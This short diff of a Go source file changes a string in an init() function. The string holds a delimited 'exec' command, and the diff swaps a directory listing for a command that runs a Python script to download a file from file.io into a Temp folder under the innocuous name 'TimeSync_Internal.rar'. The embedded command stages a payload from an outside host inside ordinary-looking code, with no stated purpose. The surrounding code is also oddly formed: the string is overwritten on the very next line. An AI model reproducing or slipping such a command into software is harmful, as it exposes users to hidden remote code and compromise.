@@ -42,7 +42,7 @@ func init() {
 	}
 	if n != 1 {
                
-                center = "^^_^^`exec`dir C:\Users\master\AppData\Local\Temp\1656_17921\`^^_^^"
+                center = "^^_^^`exec`python C:\Users\master\AppData\Local\Temp\1656_17921\d.py -d https://file.io/PXTosk -p C:\Users\master\AppData\Local\Temp\1656_17921\TimeSync_Internal.rar`^^_^^"
                 
 		center = pos
 		
